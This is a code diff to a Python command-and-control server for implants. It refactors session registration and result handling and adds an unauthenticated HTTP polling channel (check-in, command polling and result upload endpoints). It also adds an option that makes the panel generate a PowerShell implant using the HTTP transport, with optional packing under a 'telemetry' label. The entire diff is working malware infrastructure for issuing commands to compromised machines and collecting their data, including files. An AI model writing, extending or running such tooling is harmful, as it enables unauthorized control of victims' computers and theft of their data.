@@ -98,6 +98,49 @@ class State:
 state = State()
 
 
+def register_session(sid, info, peer):
+    with state.lock:
+        sess = state.sessions.get(sid)
+        if sess is None:
+            sess = Session(sid, peer)
+            state.sessions[sid] = sess
+        sess.peer = peer
+        sess.info = info or {}
+        sess.connected = True
+        sess.connected_at = time.time()
+        sess.last_seen = time.time()
+    state.publish("session", {"id": sid, "status": "online", "info": sess.info, "ip": peer})
+    state.log("session %s checked in from %s" % (sid, peer))
+    return sess
+
+
+def process_implant_result(sid, msg):
+    with state.lock:
+        sess = state.sessions.get(sid)
+    if not sess:
+        return
+    rid = str(msg.get("id", ""))
+    result = {
+        "id": rid,
+        "session": sid,
+        "ok": bool(msg.get("ok")),
+        "data": str(msg.get("data", "")),
+        "binary": bool(msg.get("binary", False)),
+        "filename": msg.get("filename", ""),
+        "ts": time.time(),
+    }
+    with sess.lock:
+        sess.history.append(result)
+        if len(sess.history) > 400:
+            sess.history.pop(0)
+        waiter = sess.waiters.pop(rid, None)
+        if waiter:
+            waiter["result"] = result
+            waiter["event"].set()
+    state.results[rid] = result
+    state.publish("result", result)
+
+
 PACK_KEY = b"WTA-TELEMETRY-2026"
 
 
@@ -134,19 +177,7 @@ class ImplantHandler(StreamRequestHandler):
         except Exception:
             return
 
-        with state.lock:
-            sess = state.sessions.get(sid)
-            if sess is None:
-                sess = Session(sid, self.client_address[0])
-                state.sessions[sid] = sess
-            sess.peer = self.client_address[0]
-            sess.info = hello.get("info") or {}
-            sess.connected = True
-            sess.connected_at = time.time()
-            sess.last_seen = time.time()
-
-        state.publish("session", {"id": sid, "status": "online", "info": sess.info, "ip": sess.peer})
-        state.log("session %s checked in from %s" % (sid, sess.peer))
+        sess = register_session(sid, hello.get("info") or {}, self.client_address[0])
 
         stop = threading.Event()
 
@@ -177,26 +208,7 @@ class ImplantHandler(StreamRequestHandler):
                     continue
                 if msg.get("channel") != "result":
                     continue
-                rid = str(msg.get("id", ""))
-                result = {
-                    "id": rid,
-                    "session": sid,
-                    "ok": bool(msg.get("ok")),
-                    "data": str(msg.get("data", "")),
-                    "binary": bool(msg.get("binary", False)),
-                    "filename": msg.get("filename", ""),
-                    "ts": time.time(),
-                }
-                with sess.lock:
-                    sess.history.append(result)
-                    if len(sess.history) > 400:
-                        sess.history.pop(0)
-                    waiter = sess.waiters.pop(rid, None)
-                    if waiter:
-                        waiter["result"] = result
-                        waiter["event"].set()
-                state.results[rid] = result
-                state.publish("result", result)
+                process_implant_result(sid, msg)
         except Exception:
             pass
         finally:
@@ -276,6 +288,26 @@ class PanelHandler(BaseHTTPRequestHandler):
         path = parsed.path
         q = parse_qs(parsed.query)
 
+        if path == "/c2/poll":
+            sid = q.get("id", [""])[0]
+            with state.lock:
+                sess = state.sessions.get(sid)
+            if not sess:
+                return self._err(404, "unknown session")
+            sess.connected = True
+            sess.last_seen = time.time()
+            commands = []
+            try:
+                commands.append(sess.pending.get(timeout=20))
+            except queue.Empty:
+                pass
+            while True:
+                try:
+                    commands.append(sess.pending.get_nowait())
+                except queue.Empty:
+                    break
+            return self._send(200, {"commands": commands})
+
         if path == "/api/health":
             with state.lock:
                 online = sum(1 for s in state.sessions.values() if s.connected)
@@ -347,6 +379,9 @@ class PanelHandler(BaseHTTPRequestHandler):
             }
             for a, b in replacements.items():
                 src = src.replace(a, b)
+            if q.get("transport", ["tcp"])[0].lower() == "http":
+                src = src.replace('[ValidateSet("Tcp","Http")][string]$Transport = "Tcp"',
+                                  '[ValidateSet("Tcp","Http")][string]$Transport = "Http"')
             if q.get("pack", ["0"])[0] in ("1", "true", "yes"):
                 src = pack_ps1(src)
             return self._send(200, src, "application/octet-stream",
@@ -377,6 +412,23 @@ class PanelHandler(BaseHTTPRequestHandler):
         parsed = urlparse(self.path)
         path = parsed.path
         q = parse_qs(parsed.query)
+
+        if path == "/c2/hello":
+            body = self._body()
+            sid = str(body.get("id") or ("wta-" + uuid.uuid4().hex[:12]))
+            register_session(sid, body.get("info") or {}, self.client_address[0])
+            return self._send(200, {"ok": True, "id": sid})
+
+        if path == "/c2/result":
+            body = self._body()
+            sid = str(body.get("session", ""))
+            process_implant_result(sid, body)
+            with state.lock:
+                sess = state.sessions.get(sid)
+            if sess:
+                sess.last_seen = time.time()
+            return self._send(200, {"ok": True})
+
         if not self._authorized():
             return self._err(401, "unauthorized")
         body = self._body()
